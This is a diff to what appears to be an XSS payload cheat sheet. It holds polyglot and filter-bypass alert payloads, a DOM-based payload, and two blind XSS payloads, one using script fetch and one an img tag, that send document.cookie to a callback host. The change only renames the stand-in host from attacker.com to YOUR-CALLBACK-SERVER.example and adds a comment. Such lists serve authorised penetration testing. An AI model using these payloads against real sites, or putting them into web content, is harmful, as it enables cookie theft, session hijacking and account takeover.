@@ -34,8 +34,10 @@ jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert('XSS') )//%0D%0A%0d%0a//</stY
 <scr<script>ipt>alert('XSS')</scr</script>ipt>
 
 # Blind XSS payloads
-<script>fetch('http://attacker.com/?c='+document.cookie)</script>
-<img src='http://attacker.com/?c='+document.cookie>
+# Replace YOUR-CALLBACK-SERVER.example with a callback host you control
+# (e.g., your own server or an OOB collaboration service) before using these.
+<script>fetch('http://YOUR-CALLBACK-SERVER.example/?c='+document.cookie)</script>
+<img src='http://YOUR-CALLBACK-SERVER.example/?c='+document.cookie>
 
 # DOM-based
 '-alert('XSS')-'
